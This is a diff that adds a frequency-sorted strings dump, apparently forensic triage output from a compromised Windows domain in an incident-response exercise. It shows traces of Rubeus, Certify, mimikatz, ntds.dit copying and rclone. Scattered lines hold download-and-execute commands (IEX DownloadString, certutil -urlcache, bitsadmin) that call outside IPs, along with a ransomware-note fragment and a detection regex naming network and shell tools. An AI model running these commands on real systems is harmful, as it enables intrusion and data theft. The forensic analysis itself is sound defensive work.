@@ -1,0 +1,1200 @@
+   6472 adm.r.cruz
+    285 svc_settle
+    153 FromBase64String
+    127 	Account Name:		adm.r.cruz@CORP.MIZANCHAIN.COM
+    122 MiniDumpWriteDump
+    108 0adm.r.cruz
+    107 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1742_99115627f4036a67
+     98 adm.r.cruz@CORP.MIZANCHAIN.COM
+     79  1058991105
+     70 HOMEPATH=\Users\adm.r.cruz
+     68 @207.0036399299114
+     64 bitsadmin
+     64 artex	agenticir
+     57 APPDATA=C:\Users\adm.r.cruz\AppData\Roaming
+     55 USERPROFILE=C:\Users\adm.r.cruz
+     55 ForceLogsInMiniDump
+     53 certutil
+     51 schtasks
+     50 USERNAME=adm.r.cruz
+     50 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Local
+     48 schtasks.exe
+     42 CORP.MIZANCHAIN.COMsvc_settle
+     38 Win32_Process
+     37 Path=C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+     35 CORP.MIZANCHAIN.COMsvc_settle0&
+     34 DownloadString
+     34 CORP.MIZANCHAIN.COMsvc_settle0
+     32 H207.0036399299114}}
+     30 MIZAN\svc_settle
+     29 CORP.MIZANCHAIN.COMadm.r.cruz0&
+     29 CORP.MIZANCHAIN.COMadm.r.cruz0
+     25 10589911
+     24 P9":1047382883759.99911
+     24 >adm.r.cruz@CORP.MIZANCHAIN.COM
+     23 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\
+     22 $adm.r.cruz
+     21  LNAME=adm.r.cruz
+     21 CORP.MIZANCHAIN.COMadm.r.cruz
+     21 bitsadmin.exe
+     21 >adm.r.cruz@CORP.MIZANCHAIN.COM</	&
+     20 Rubeus
+     19 certutil.exe
+     17 Username: MIZAN\adm.r.cruz
+     17         User = MIZAN\adm.r.cruz
+     17 Name:		adm.r.cruz@CORP.MIZANCHAIN.COM
+     17 C_3FCCA9ADA50D7C661A7F1429163C1F0A991115C519EC8C463784C57349D28FCA
+     16 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>9348</ThreadId>
+     16 D1070098854023.9911
+     16 comsvcs.dll
+     15 D1032705955263.99911
+     15 	Account Name:		adm.r.cruz
+     15 207.0036399299114}},"source_lag_time^
+     14 mk.exe 1355264
+     14    dc01  DNS records: 0/3   svc_settle enabled: True"}},.
+     14 === adm.r.cruz
+     14 @65751871794.999911
+     14 <207.003639929911
+     13 p3978fbf1db9c790fc52839911d6eb
+     13 Name:\t\tadm.r.cruz@CORP.MIZANCHAIN.COM.3
+     13 ID  STATE   IDLE TIME  LOGON TIME\n adm.r.cruz
+     13 https://velociraptor-client.agenticir.si/reader
+     13 batch_read_period":{"histogram":{"count":15,"max":1932128386500,"mean":182698378180,"median":30009102500,"min":2036664100,"p75":151437533700,"p95Ba
+     12 Rubeus.Asn1
+     12 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>2888</ThreadId>
+     12 if-none-match: 18117106609881991117
+     12  bitsadmin
+     12 adm.r.cruz5
+     11 x   :  adm.r.cruz (NT_PRINCIPAL)
+     11 rclone
+     11 MiniDumpWithThreadInfo
+     11 dHOMEPATH=\Users\adm.r.cruz
+     11 \certutil.exe
+     11 Certify.exe 995840
+     11 061025083246Z
+     10 Tadm.r.cruz
+     10 Rubeus.lib.Interop
+     10 P9":1062658621889.99911
+     10  Name:		adm.r.cruz@CORP.MIZANCHAIN.COM
+     10 mimikatz
+     10         Connected User = MIZAN\adm.r.cruz
+     10 ATTm589911
+     10 ARTEX-ESC1-PKINIT-PROOF 2026-12-06T20:56:59.7534505+00:00
+     10 adm.r.cruz@n;
+     10 adm.r.cruz0
+     10 30009102500,"min":2036664100,"p75":151437533700,"p95Ba
+      9 RunAs User: MIZAN\adm.r.cruz
+      9 ntds.dit
+      9 MiniDumpWriteDum
+      9 MiniDumpReadDumpStream
+      9 Certify.exe 995840 
+      9 .adm.r.cruz
+      8 VEN_1000&DEV_00C8&SUBSYS_01991137
+      8 Rubeus.exe 474112
+      8 procdump
+      8 ntdsutil_shadowcopy_access
+      8 MiniDump
+      8 ed to https://velociraptor-client.agenticir.si/control
+      8 [*] Building AS-REQ (w/ PKINIT preauth) for: 'corp.mizanchain.com\adm.r.cruz'
+      8 991118
+      8 201420152016201720182019202020212022202320242025202620272028202920302031203220332034203520362037201320122011201020092008200720062005200420032002200120001999199819971996199519941993199219911990198919881987198619851984198319821981198019791978197719761975197419731972197119701969196819671966196519641963196219611960195919581957195619551954195319521951195010001024139400009999comom
+      8 10589911&
+      8 061025083600Z
+      8 061025083035Z
+      7 WHO=mizan\adm.r.cruz
+      7 VID_03F0&PID_9911&MI_03
+      7 velociraptor-client.agenticir.si:443
+      7 [*] Template                : MizanVPNUser
+      7 start_time_procdump_a
+      7 Rubeus.Helpers+<Split>d__0
+      7 MiniDumpW
+      7 Invoke-WebRequest
+      7 =hHForceLogsInMiniDump5h
+      7 	HForceLogsInMiniDump
+      7 Example: "root/cimv2/Win32_Process"
+      7 DownloadStringCompletedEventHandler
+      7 DownloadStringCompletedEventArgs
+      7    dc01  DNS records: 3/3   svc_settle enabled: True"}},.
+      7 .?AV<lambda_3978fbf1db9c790fc52839911d6eb8d6>@@
+      7 [*] Authenticating as        : corp.mizanchain.com\svc_settle
+      7 (adm.r.cruz@V
+      7 {AAC36625-3209-4291-AC1F-DB088AA99117}
+      7 8227.13991163475*g
+      7 3212799119
+      7 3116991118
+      7 2991153294
+      7 <207.003639929911nT
+      7 #0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+      6 Win32_ProcessTrace
+      6  velociraptor-client.agenticir.si0Y0
+      6 Tsvc_settle
+      6 t	10250~(
+      6 [*] Subject                 : CN=adm.r.cruz
+      6 [*] Subject Alt Name(s)     : adm.r.cruz@corp.mizanchain.com
+      6 sekurlsa
+      6 \schtasks.exe
+      6 Rubeus.exe  474112
+      6 Rubeus.exe
+      6 Rubeus.Commands
+      6 rclone.exe
+      6 R_047A99119274A40492679B3B544E38CE355502E2EAB9697E723DFB904A0AB1E2.754.1822744511.520
+      6 preauth) for: 'corp.mizanchain.com\adm.r.cruz'.
+      6 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>8948</ThreadId>
+      6 pifm\Active Directory\ntds.dit
+      6 OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft
+      6 ,MiniDumpWithMD0ThreadData
+      6 MiniDumpType
+      6 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:31:28Z"}
+      6 in":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"resource":{"service.instance.id":"4d732866-38dc-4cbf-89be-92b2daa9d4aa","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.signal":"logs","monitori
+      6 FromBase64StringV
+      6 ds\ds\src\util\ntdsutil\fsmoxfer.cxx
+      6    dc01  DNS records: 3/3   svc_settle enabled: Trueq
+      6 DataMIZAN\adm.r.cruz10.00.	
+      6 /c schtasks /create /sc onstart /tn "
+      6 CORP.MIZANCHAIN.COMadm.r.cruz	(
+      6 CN=adm.r.cruz
+      6 certutil_urlcache
+      6 bitsadmin /transfer
+      6 ARTEX-ESC1-PKINIT 2026-12-06T20:55:44.9303014+00:00 host=dc01
+      6 8kubeconfig_file
+      6 8991145149.37113rS
+      6 6XUser = MIZAN\adm.r.cruz
+      6 4bit	bit 	19911
+      6 28991176J
+      6 2355199118
+      6  2159911551
+      6 199113
+      5 yCN=MizanVPNUser,CN==
+      5 WMI|Win32_Processor
+      5 `(*Win32_Process).getHandl
+      5 <ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      5 velociraptor-client	agenticir
+      5 	UserId=MIZAN\adm.r.cruz
+      5 Usage : sysret.exe <option> <argument>Windows Kernel Intel x64 Sysret Vulnerability (MS12-042)Exploited by ShahriyarHackTool:Win64/ATPMiniDump!lsa
+      5 ting StableUserId for account ID = L.adm.r.cruz Type = Anonymous and app "}
+      5 -{"@timestamp":"2026-12-07T04:20:22.409Z","event":{"outcome":"failure","action":"Kerberos Service Ticket Operations","created":"2026-12-07T04:20:23.889Z","dataset":"system.security","module":"system","code":"4769","kind":"event","provider":"Microsoft-Windows-Security-Auditing"},"input":{"type":"winlog"},"data_stream":{"dataset":"system.security","namespace":"mizan","type":"logs"},"agent":{"type":"
+      5 Rubeus.Win32.Rpc
+      5 Rubeus.Ndr.MIDL_SYNTAX_INFO32
+      5 Rubeus.Ndr.MIDL_STUB_DESC32
+      5 !Rubeus.Ndr.CInterfaceStubHeader32
+      5 Rubeus.
+      5 RP.MIZANCHAIN.COMsvc_settle
+      5 		RC4-HMAC-OLD-EXP</Param><Param>0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:25:09.1945546Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="
+      5 ProcDump,procdump,Sysinternals process dump utility
+      5 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>9348</ThreadId>
+      5 pifm\Active Directory\ntds.dit	
+      5 PANCHAIN.COMadm.r.cruz
+      5 P Admins:  adm.r.cruz,6g
+      5 p9991107003500stddevhistogramcount
+      5 onecoreuap\admin\enterprisemgmt\dmcertutils\lib.
+      5 ntdsutil.pdb
+      5 ntdsutil.exe
+      5 ^== ntds.dit and the NTDS folder (4663; a shadow copy keeps the SACL, so a VSS copy shows up too),
+      5 `Name:		adm.r.cruz@CORP.MKI?b 
+      5 MiniDumpWithProcessThreadData
+      5 MiniDumpWithFullMemory
+      5 MiniDumpWithDataSe:
+      5 MiniDumpNormal
+      5 _{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control aft
+      5 L1058991100
+      5 invoke-mimikatz
+      5 invoke-massmimikatz
+      5 HForceLogsInMiniDump
+      5 h-client.agenticir.si/contro
+      5 gpo_schtasks
+      5   foreach ($n in $files.Keys) { [IO.File]::WriteAllBytes("$root\$n", [Convert]::FromBase64String($files[$n])) }
+      5           Example: "root/cimv2/Win32_Process"
+      5           Example: "Microsoft.Management.Infrastructure.CimInstance#Win32_Process"
+      5 	<Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data>
+      5 D14299113582.617188
+      5 countName=svc_settle)(objectClass=user
+      5 -client.agenticir.si/reader after wait
+      5 certutil -v -store -silent My
+      5 CD_80F2A8BB68908972D2F32AF3261534B465EDA63A51C25EED6DC37566B11B9550.719.3811399115.309
+      5 CD_418C5DB6A4996A7931075FA27FB4B9D160A819D899115082794D414F286000CD.432.2340535268.242
+      5 bing_time":{"histogram":{"count":1862,"max":438686631000,"mean":96819911726.95312,"median":568182630
+      5 ARTEX-ESC1-DA 2026-12-06T20:54:56.6782614+00:00 host=dc01
+      5 ANY,mimikatz
+      5 adm.r.cruz pwdLastSet 2026-12-05 00:11:01Z\nj(
+      5 `Account Name:		adm.r.cruz@CORP.MIZANCHAIN.COM
+      5 91d2991186bd0
+      5 8Xkubeconfig"
+      5 ;4":"adm.r.cruz@V
+      5 4$adm.r.cruz
+      5 361025083035Z0E1
+      5 119911=
+      5 10589911&Q
+      5 >0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:22:17.2835670Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="ServiceName">dc01$</Data><Data N
+      5 0:"adm.r.cruz@Vp
+      5 $svc_settle	(
+      5  $dare	10250
+      5 $23ccdf63-423f-4dff-a9b6-92a499119156
+      4 Y-FileWithRetries$githubUrl = (Invoke-WebRequest -Uri $pastebinUrl -UseBasicParsing -ErrorA	h
+      4 WriteMiniDump
+      4 :\windowsadm.r.cruz
+      4 Win32_Processor
+      4 ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process
+      4  velociraptor-client.agenticir.si0
+      4  velociraptor-client.agenticir.si
+      4 [*] Using PKINIT with etype rc4_hmac and subject: CN=adm.r.cruz 
+      4   UserName                 :  adm.r.cruz (NT_PRINCIPAL)
+      4 UH2_cf619934b99110211
+      4 u0@070098854023.9911
+      4 TUsing PKINIT with etype rc4_hmac and subject: CN=adm.r.cruz 
+      4 t!#SCRIPT:PowerShell/RubeusMain
+      4 TMP=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC\Temp
+      4 TEMP=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC\Temp
+      4 ?tadm.r.cruz@CORP.MIZANCHAIN.COMJ
+      4 tadm.r.cruz@CORP.MIZANCHAIN.COM
+      4 tadm.r.cruz1
+      4 T$dismId = @(Get-CimInstance "Win32_Process" -Filter "Name = 'DismHost.exe' AND Parent
+      4 stddev":61303267690.02958}},"received_events_count":{"histogram":{"count":181,"max":512,"mean":215.91712707182322,"median":138,"min":1,"p75":484,"p95":512,"p99":512,"p999":512,"stddev":207.0036399299114}},"source_lag_time":{"histogram":{"count":39081,"max":8659750100,"mean":1998534413.1835938,"median":943079900,"min":9903900,"p75":2010946075,"p95":8447592725,"p99":8592812025,"p999":8659704650,"std
+      4 spelling	tofy	tify	10250
+      4 spelling	rol,	rol 	10250
+      4 spelling	ndiw	ndow	10250
+      4 spelling	e ma	e ex	19911
+      4 spelling	bit	bit 	19911
+      4 sion><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>8948</ThreadId><EventRecordId>1049278</EventRecordId></DataItem><DataItem type="System.Event.LinkedData" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd" time="2026-12-07T04:22:01.0733372Z"><EventOriginId>526ebbd4-4688-486a-b82a-3336b9c662fd</EventOriginId><Publi
+      4 Signal{datapoint}UNKNOWN OP!LambdaArrowevent_indexGeoIP2-City%w type: %skube-system{r
+      4 =shell("cmd/ccertutil.exe-urlcache-split-f""http://3.112.243.28/tun/7705221205.bat""
+      4 Sender: Connected to https://velociraptor-client.agenticir.si/control
+      4 !#SCPT:bitsadmin.AppData.A
+      4 schtasks.exe /RUN /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup" /I[-] ShellExecuteEx[+] Running embedded 1.exe[+] Administ
+      4 schtasks.exe /delete /tn uac /fyour personal information are encrypted by 7ev3nbcdedit /set {current} recoveryenabled offb
+      4 schtasks.exe /create /st s
+      4 schtasks /create /tn "MicrosoftEdgeUpdateSecurityCores" /tr/sc minute /mo 1 /ru "SYSTEM" /F/sc minute /mo 1 /RL HIGHEST\WindowSecurityUpdates\
+      4 schtasks /Create /SC MINUTE /TNs
+      4 , schtasks /
+      4 SAM=adm.r.cruz UPN=adm.r.cruz@mizanchain.com SID=S-1-5-21-2125119760-3374649821-188723107-1127 DN=CN=Renzon Cruz (admin),OU=Admins,OU=MizanChain,DC=corp,DC=mizanchain,DC=com
+      4 Rubeus.Ndr.Marshal.INdrConformantStructure.GetConformantDimensions
+      4 Rubeus.Ndr
+      4 Rubeus.Kerberos
+      4 Rubeus.exe 474112	W CERTIFY
+      4 Receiver C.fc399f74a8298493: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      4 rclone.exe 
+      4 rclone	
+      4 		RC4-HMAC-OLD-EXP</Param><Param>0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:23:49.0286422Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="
+      4 		RC4-HMAC-OLD-EXP</Param><Param>0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:22:01.0712939Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="
+      4 qhttps://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T03:33:31Z"}
+      4 PTcmd /c certutil -decode 
+      4 :\programData\rclone.exeN
+      4 procdump.exe
+      4 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>3020</ThreadId>
+      4 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>8948</ThreadId>
+      4 powershell_reflective_mimikatzpowerkatz.dllk
+      4 Path=C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps;
+      4 >> ParameterBinding(): name="out"; value="C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad"
+      4 P.agenticir.si/control-T.I
+      4 P.agenticir.si/control
+      4 Padm.r.cruz@CORP.MI
+      4 out"; value="C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad"q
+      4 onecoreuap\admin\enterprisemgmt\dmcertutils\lib\dmcertutils.cpp
+      4 ^== ntds.dit and the NTDS folder (4663; a shadow copy keeps the SACL, so a VSS copy shows up too),pSACL read+write on F:\\
+      4 no refresh token found - run `rclone config reconnect`oauth2/google:
+      4 N[*] Building AS-REQ (w/ PKINIT preauth) for: 'corp.mizanchain.com\adm.r.cruz'
+      4 nA9vKitqKpa9LkJ3dHYV/C8skcKwgBRDQc+pcQTouL+f/RTtOHLw6vSFNDHYtjONZeDGevA8LTTf1pQpYtIijyPuIj/TSO/mQ4slmnWgFD0WNmw851ARJxMTfIwoieuNOcK9NDySpbzg6WN1S7jx3b+BfhU5jPnDuTaTWZV7uL52aKD0t6YcQRb5oQrTMEWLT46pGfE+Vg9HIEruxb99W6JkL7OxxsIZBmaez5znBJlUMRVi/Bi22wbO/NCbwdL4Gi8rTNk9wNkB0hN97KeCMKQQTq7SGHhH+LDV/wFUr8Bd5f2fPMe03LutRm2NezP1j/lk6qGVuplCB8m9LQP+wd9x1+62KNdI5D0eIgtF79LGtnPA5FSm/Ui7d0LwYxrJfXJaA+5YqTnNxF57
+      4 mtlsaltsfipsDisk^lw$19701971197219731974197519761977197819791980198119821983198419851986198719881989199019911992199319951997199819992000200120022003200420052007200820092010201120122013201420152016201720182019202020212022202320242026202720282029203020312032203320342035203620372038203920402041204220432044204520462047204820492050205120522053205420552056205720582059206020612062206320642065206620672068
+      4 mk.exe      1355264
+      4 mizanchain.com\adm.r.cruz'
+      4 MiniDumpWithUnloadedModules
+      4 MiniDumpWithPrivateReadWriteMemory
+      4 MiniDumpWithoutOptionalData
+      4 MiniDumpWithHandleData
+      4 MiniDumpWithFullMemoryInfo
+      4 MiniDumpWithDataSegs
+      4 MiniDumpWithCodeSegs
+      4 MiniDumpScanMemory
+      4 MiniDumpFilterModulePaths
+      4 MiniDumpFilterMemory
+      4 m589911
+      4 Lua:PeOriginalName!rclone.exe
+      4 {"log.level":"info","@timestamp":"2026-12-06T19:11:26.416Z","message":"Non-zero metrics in the last 30s","resource":{"service.instance.id":"4d732866-38dc-4cbf-89be-92b2daa9d4aa","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.kind":"receiver","component":{"binary":"metricbeat"
+      4 {"log.level":"info","@timestamp":"2026-12-06T19:11:26.413Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","otelcol.component.id":"metricbeatreceiver/_agent-component/beat/metrics-monitoring","otelcol.component.kind":"receiver","component":{"binary":"metricbeat","dataset":"elastic_agent.metricbeat","id":"beat/metrics-monitoring","type":"beat/metrics"},"service.name":"metric
+      4 {"log.level":"info","@timestamp":"2026-12-06T18:39:55.946Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      4 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC
+      4 LForceLogsInMiniDump
+      4 {"level":"info","msg":"Receiver C.fc399f74a8298493: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":'%|
+      4 LCN=svc_settle,OU=Service Accounts,OU=MizanChain,DC=corp,DC=mizanchain,DC=com
+      4 LCN=svc_settle,OU=	)
+      4 l.agenticir.si/
+      4 %L742_99115627f4036a67
+      4 JhnamStealer.datschtasks /delete /f /tn "JhnamSystemdism /online /enable-feature /featurename:NetFx3 /all /quiet /norestartTrojan:PHP/Webshell.MBZ!MTB
+      4 I,(): MiniDumpf3
+      4 ifm\Active Directory\ntds.dit
+      4 (?i)(?:\b(?:cat|tac|xxd|hexdump|strings|grep|awk|sed|tar|zip|unzip|7z|gzip|scp|rsync|curl|wget|nc|ncat|socat|ssh|sftp|ftp|base64|openssl|gpg|certutil|powershell|pwsh|iex|invoke-expression|invoke-webrequest|invoke-restmethod|get-content|out-file|set-content|copy-item|move-item|remove-item|start-process|new-object|reg\.exe|regedit|sc\.exe|schtasks|wmic|bitsadmin|mshta|regsvr32|rundll32|whoami|system
+      4 I2026/12/05-10:05:52.007 4f0 Creating DB C:\Users\adm.r.cruz\AppData\Local\"
+      4 I$adm.r.cruz
+      4 @HUSERNAME=adm.r.cruz
+      4 https://velociraptor-client.agenticir.si/
+      4 hMiniDumpWithPrivateReadWrit
+      4 ":{"histogram":{"count":15,"max":1932128386500,"mean":182698378180,"median":30009102500,"min":2036664100,"p75":151437533700,"p95Ba
+      4 hine that was accessed, which is often a different machine than the domain controller which issued the service ticket.\n\nPre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.","host":{"mac":["7C-1E-52-3F-AB-A0"],"name":"dc01","hostname":"dc01","architecture":"x86_64","os":{"kernel":"10.0.26100.33828 (WinBuild.160101.0800)","build":"26100.33828","type
+      4 HFromBase64String
+      4 HForceLogsInMiniDump=
+      4 	h<adamntds.dit
+      4 Gdclient.agenticir.si/reader
+      4 f!schtasks.exe.mui
+      4 f!schtasks.exe
+      4 /FromBase64String
+      4 ForceLogsInMiniDump5x
+      4 f!ntdsutil.exe.mui
+      4 f!ntdsutil.exe
+      4 ert;Vopf;Vscr;Wopf;Wscr;Xopf;Xscr;YAcy;YIcy;YUcy;Yopf;Yscr;Yuml;ZHcy;Zdot;Zeta;Zopf;Zscr;andd;andv;ange;aopf;apid;apos;ascr;auml;bNot;bbrk;beta;beth;bnot;bopf;boxH;boxV;boxh;boxv;bscr;bsim;bsol;bull;bump;cdot;cent;chcy;cirE;circ;cire;comp;cong;copf;copy;cscr;csub;csup;dArr;dHar;darr;dash;diam;djcy;dopf;dscr;dscy;dsol;dtri;dzcy;eDot;ecir;edot;emsp;ensp;eopf;epar;epsi;escr;esim;euml;euro;excl;flat;f
+      4 End time: 20261206210250
+      4 dTmimikatz
+      4 D14.601769911504425y
+      4 D1047382883759.99911
+      4 C:\Users\adm.r.cruz\AppData\Local\Packages\"
+      4 C:\Users\adm.r.cruz\AppData\Local\M
+      4 C:\Users\adm.r.cruz
+      4 @/c schtasks /create /tn "{0}" /tr "{1}" /SC MINUTE /MO 1 /IT /F/
+      4 cs\adm.r.cruz\AppData\Roaming
+      4 CORP.MIZANCHAIN.COMsvc_settle	(
+      4 CookieKatz(MiniDump)?\.pdb$
+      4 COMsvc_settle0
+      4 /cmd /c schtasks /query /tn TimeUpdate > NUL 2>&1 || schtasks /create /sc minute /mo 
+      4 certutil -urlcache -split -f http
+      4 certutil.pdb
+      4 certutilExploit:Script/SharePointEicar
+      4 certutil	
+      4 C_C955FE3691938CB4E504845F7B7CF5F1DDE17A84F886B06E297A90849911ACC8
+      4 /C bitsadmin /transfer myDownload /Download /Priority HIGH 
+      4 C_6712AFFCD639911A45E9ECF00AE5E5ACB9111263901FCCB409FA48F9C0CF54D4
+      4 C_418C5DB6A4996A7931075FA27FB4B9D160A819D899115082794D414F286000CD
+      4 bitsadmin.A
+      4 beros Service Ticket Operations","event_data":{"ServiceSupportedEncryptionTypes":"0x1C (RC4, AES128-SHA96, AES256-SHA96)","DCAvailableKeys":"RC4, AES128-SHA96, AES256-SHA96","TicketOptions":"0x40810000","TargetUserName":"adm.r.cruz@CORP.MIZANCHAIN.COM","TargetDomainName":"CORP.MIZANCHAIN.COM","ServiceSid":"S-1-5-21-2125119760-3374649821-188723107-1000","IpPort":"0","ClientAdvertizedEncryptionTypes
+      4 amData\Bschtasks /delete /tn BrowserCleanup /fn&
+      4 >.agenticir.si/reader
+      4 	agenticir
+      4 adm.r.cruz@mizanchain.com0N
+      4 adm.r.cruzi
+      4 ,\adm.r.cruz'.
+      4 ><9911b3995b0d6251
+      4 <99114132cfd22ff2v0
+      4 8a4cb605b39e0bd5082450b32a910250
+      4 5199118n
+      4 49911N^
+      4 >49911b3995b0d62I
+      4 480CC70489911BC9
+      4 36399299114}},"source_lag_time":{"histogram":{"count":39081,"max":8659750100,"mean":1998534413.1835938,"median":943079900,"min":9903900,"p75":2010946075,"p95":8447592725,"p99":8592812025,"p999":8659704650,"stddev":2427341698.1224484}}}},"winlog-windows_sysmon_operational-772284b7-810e-49f7-b401-b90ca296b2d7":{"events_pipeline_published_total":150,"events_pipeline_total":150,"winlog-windows_sysmon_
+      4 361025083246Z0G1
+      4  212799119	
+      4 1e786eee9911
+      4 1C:\Users\adm.r.cruz\AppData\Local\"
+      4 10250F
+      4 102500:*
+      4 ":"0x2d","TargetUserName":"adm.r.cruz@K
+      4 0.agenticir.si	
+      4 0589911
+      4 $adm.r.cruz	S
+      4 <$adm.r.cruz:
+      4 %$adm.r.cruz.`
+      4 $2629911925
+      3 z xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</9
+      3 z6r{,	adm.r.cruz@K
+      3 Y$adm.r.cruz
+      3 X[*] Using PKINIT with etype rc4_hmac and subject: CN=adm.r.cruz \n[*] Building AS-REQ (w/
+      3 X[*] Using PKINIT with etype rc4_hmac and subject: CN=adm.r.cruz 
+      3 x.PowerShell (MIZAN\adm.r.cruz c
+      3 x-ms-request-id: 66c99112-d40d-4b26-b470-9abb3b41fac6z]	
+      3 xBehavior:Win32/Mhstacertutil.B
+      3 X.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:53:28Z"}
+      3 xagenticir.si/control after wait
+      3 x>adm.r.cruz@CORP.MIZANCHAIN.COM
+      3 x11compoume:		adm.r.cruz@CORP.MIZANCHAIN.COM
+      3 -WindowStyle Hidden -Command "IEX(New-Object System.Net.WebClient).DownloadString('http://176.124.206.88:9578/shell.ps1-
+      3 %windir%\PSEXESVC.exe
